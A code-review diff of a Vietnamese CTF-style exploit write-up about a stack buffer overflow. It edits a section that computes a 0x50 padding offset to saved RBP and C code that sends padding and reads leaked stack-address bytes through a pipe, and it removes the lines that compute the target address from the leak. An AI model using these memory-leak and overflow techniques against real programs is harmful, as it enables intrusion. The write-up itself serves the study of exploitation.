@@ -520,7 +520,7 @@ Khi xác định hướng đi, tôi tiến hành phân tích và tính toán t�
 	</kbd>
 </p>
 <p align="center">
-	<b>Hình 5.4c: phân tích ngăn xấp và tính toán số lượng cho tải trọng.</b>
+	<b>Hình 5.4c: phân tích ngăn xếp và tính toán số lượng cho tải trọng.</b>
 </p>
 
 dựa vào kết quả, tôi đã xác định địa chỉ của saved RBP là `0x7fffffffe420`, để biết được khoảng cách giữa vùng nhớ hiện tại trên ngăn xếp mà RSP đang trỏ tới (đây là địa chỉ vùng đệm sau khi `read()` được gọi) đến vùng nhớ của saved RBP, tôi chỉ cần lấy hai địa chỉ trừ cho nhau để ra kết quả. Do đó, `0x7fffffffe420 - 0x7fffffffe3d0 = 80` tương đương `0x50` nếu chuyển sang hệ cơ số 16 và giá trị này đáp ứng vừa đủ sức chứa của bộ đệm tại hàm `get_name()` (đã được dịch ngược tại [Hình 4.2b](#hinh-4-2-khamphahamgetname)).
@@ -528,7 +528,9 @@ dựa vào kết quả, tôi đã xác định địa chỉ của saved RBP là 
 Khi đã có đủ dữ liệu cần thiết, bước tiếp theo tôi cần lập trình nên cơ chế cung cấp padding và lấy địa chỉ bị rò rỉ tại saved RBP:
 
 ```c
-	int len = strlen("What's your name?\n>\nHello \n"); //tập hợp để đếm số chuỗi output của chương trình.
+	int len = strlen("What's your name?\n>\nHello \n"); /*tập hợp để đếm số
+                                                          chuỗi output của
+                                                          chương trình.*/
 	printf("Len will clean: %d\n", len);
 
 	//khởi tạo padding 'A'
@@ -542,12 +544,17 @@ Khi đã có đủ dữ liệu cần thiết, bước tiếp theo tôi cần l�
 	//đọc dọn dẹp 0x50 byte 'A'
 	int total = 0;
 	while(total < offset){
-		n = read(pipe_to_parent[0], buf + total, sizeof(buf) - total - 1); //Bài học: khi read() đã đọc ký tự trong ống, nó sẽ không còn trong đấy nữa vì đã được đọc sang bộ đệm tạm. Giống máy hút.
+		n = read(pipe_to_parent[0], buf + total, sizeof(buf) - total - 1); 
+        /*Bài học: khi read() đã đọc ký tự trong ống,
+          nó sẽ không còn trong đấy nữa vì đã được đọc
+          sang bộ đệm tạm. Giống máy hút.*/
 		if(n <= 0) break;
 		total += n;
 	}
 
-	printf(YELLOW "[+] Information (n = %d, total = %d) of buffer after clean the pipe_to_parent: " RESET "'{", n,total);
+	printf(YELLOW "[+] Information (n = %d, total = %d)"
+                   "of buffer after clean the pipe_to_parent: "
+           RESET "'{", n,total);
 	for(int a = 0; a < total; a++){
 		printf("%c",buf[a]);
 	}
@@ -557,14 +564,9 @@ Khi đã có đủ dữ liệu cần thiết, bước tiếp theo tôi cần l�
 	uint64_t byte_leak[8] = {0};
 	n = read(pipe_to_parent[0], byte_leak, 6);
 	if(n != 6){fprintf(stderr, "\n[ERR] Ko doc du 6 byte\n"); return -1;}
-
-	//little endian lại thành một địa chỉ hoàn chỉnh của ngăn xếp.
-	uint64_t stack_leak[8];
-	memcpy(&stack_leak, byte_leak, 6);
-	*stack_leak -= 0x220; // target = leak - 0x220
-	printf("[+] Stack leaked = 0x%lx, the text transmit: %s\n", stack_leak, stack_leak);
-
 ```
+
+Cơ chế hoạt động:
 
 ### 5.5 Tính toán địa chỉ và gia công tải trọng khai thác
 ### 5.6 Gửi payload và khởi tạo bidirectional I/O relay giao tiếp với chương trình mục tiêu
